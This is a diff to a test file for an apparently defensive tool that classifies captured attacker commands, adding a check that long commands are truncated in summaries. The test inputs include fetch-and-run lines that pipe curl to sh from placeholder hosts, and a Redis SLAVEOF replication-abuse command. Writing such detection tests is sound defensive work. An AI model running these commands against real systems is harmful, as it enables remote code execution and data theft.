@@ -22,6 +22,7 @@ def test_command_labels():
     fetched = reconstruct(_bundle(["curl http://203.0.113.5/a | sh"]))
     assert fetched.primary == "fetch_and_run"
     assert "не исполнялась" in fetched.summary
+    assert "..." in reconstruct(_bundle(["curl http://x/" + "a" * 200 + " | sh"])).summary
     assert reconstruct(_bundle(["uname -a", "curl http://x/a | sh"])).primary == "fetch_and_run"
     assert reconstruct(_bundle(["curl http://x/a.sh", "sh a.sh"])).primary == "fetch_and_run"
     assert reconstruct(_bundle(["SLAVEOF 10.1.2.3 6379"])).primary == "abuse_verb"
